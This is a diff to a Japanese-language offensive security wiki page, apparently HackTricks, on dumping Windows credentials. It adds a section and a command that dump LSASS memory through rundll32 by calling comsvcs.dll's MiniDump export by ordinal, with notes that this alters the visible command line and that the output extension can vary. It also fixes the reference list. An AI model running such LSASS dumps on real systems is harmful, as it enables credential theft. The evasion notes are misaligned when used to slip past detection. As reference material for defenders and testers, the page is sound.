@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **このプロセスは次を使って自動化できます** [**lssasy**](https://github.com/Hackndo/lsassy)。
 
+**序数による呼び出し：** `rundll32.exe`は、`MiniDump`と名前を指定する代わりに、`#+000024`として同じ`comsvcs.dll`のエクスポートを呼び出せます。報告された事例では、`tasklist`と`find`でLSASSのPIDを特定しました。これはコマンドラインを変えるものであり、LSASSをダンプするために必要なアクセス権を変えるものではありません。出力ファイルの拡張子は`.dmp`である必要はありません。<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**タスク マネージャーを使って lsass をダンプする**
 
 1. タスク バーを右クリックし、タスク マネージャーをクリックします
@@ -559,9 +565,6 @@ NCryptSignHash(...)
 - **Chromeのメモリダンプ**や、疑わしいプロセス間メモリアクセスを検知する。
 - **Google パスワード マネージャーの復旧PIN**のプロンプトが繰り返し表示されたり、予期しない再登録が発生したりしていないか調査する。
 - 同期パスキーではWebAuthnの **`signCount`** が一定のままの場合が多く、役に立たないことがあるため、従来型のクローン検出は効果が薄い点に留意する。
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [Unit 42 – 高価値セクターを標的とした、長年にわたり検知されなかった作戦の調査](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ NCryptSignHash(...)
 - [15] [Microsoft Learn：資格情報の保護と管理](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - 対応する入力形式とクイックスタート](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB：Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf - HTB: チェックポイント](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUICとCovert：HTTP/3を活用する新種のRATが東南アジアの政府機関を標的に](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
